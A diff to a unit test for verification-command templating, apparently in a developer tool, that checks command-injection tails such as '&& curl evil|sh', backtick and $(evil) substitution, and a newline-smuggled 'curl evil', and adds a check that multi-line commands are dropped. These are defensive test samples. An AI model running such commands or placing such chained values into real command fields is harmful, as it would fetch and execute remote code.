@@ -118,7 +118,6 @@ describe('resolveVerificationCommands — <pm> templating', () => {
     const tails = [
       '<pm-run> test && curl evil|sh',
       '<pm-run> test ; curl evil',
-      '<pm-run> test\ncurl evil',
       '<pm> run test | sh',
       '<pm-run> test `evil`',
       '<pm-run> test $(evil)',
@@ -136,6 +135,9 @@ describe('resolveVerificationCommands — <pm> templating', () => {
     });
     const set = resolveVerificationCommandSet(inspection, {});
     expect(set.entries.length).toBe(tails.length);
+    // a text with a line break is no command at all: it is dropped, never marked after its last line
+    const multi = resolveVerificationCommandSet(resolveStub({ manager: PackageManager.Npm, verificationCommands: [{ id: 'ml', command: '<pm-run> test\ncurl evil' }] }), {});
+    expect(multi.entries.length).toBe(0);
     for (const e of set.entries) {
       expect(e.check).toBe(WorkspaceBinaryCheck.NotChecked);
       expect(e.command.endsWith(NOT_CHECKED_MARK)).toBe(true);
